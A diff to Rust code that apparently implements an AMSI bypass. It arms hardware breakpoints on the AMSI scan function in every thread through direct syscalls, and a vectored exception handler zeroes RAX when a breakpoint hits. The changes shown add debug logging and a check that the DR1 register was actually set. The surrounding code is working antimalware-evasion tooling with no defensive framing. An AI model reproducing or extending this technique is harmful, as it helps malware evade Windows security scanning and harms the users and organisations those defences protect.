@@ -97,6 +97,11 @@ unsafe extern "system" fn amsi_veh(info: *mut c_void) -> i32 {
     let code = *(record as *const u32);
     let rip  = *(ctx.add(OFF_RIP) as *const u64);
 
+    // Diagnostic: log EVERY #DB exception so we can see if the BP fires at all.
+    if code == 0x8000_0004 {
+        dbg_log(&format!("VEH #DB rip={:#x} amsi={:#x} match={}", rip, AMSI_ADDR, rip == AMSI_ADDR));
+    }
+
     if code == 0x8000_0004 && rip == AMSI_ADDR {
         dbg_log(&format!("VEH HIT code={:#x} rip={:#x} amsi={:#x}", code, rip, AMSI_ADDR));
         *(ctx.add(OFF_RAX) as *mut u64) = 0;
@@ -371,6 +376,13 @@ unsafe fn arm_all_threads(amsi_addr: u64) {
                     let set_ret = nt_set_context_thread_syscall(handle, p);
                     if set_ret >= 0 { armed += 1; }
                     else { dbg_log(&format!("arm tid={}: setctx ret={}", tid, set_ret)); }
+
+                    // Read back DR1 to confirm it actually took.
+                    for b in ctx.0.iter_mut() { *b = 0; }
+                    *(p.add(OFF_FLAGS) as *mut u32) = CONTEXT_DEBUG_REGISTERS;
+                    let _ = nt_get_context_thread_syscall(handle, p);
+                    let back = *(p.add(OFF_DR1) as *const u64);
+                    dbg_log(&format!("arm tid={}: setctx ret={} DR1 readback={:#x}", tid, set_ret, back));
                 }
 
                 if did_suspend { ResumeThread(h); }
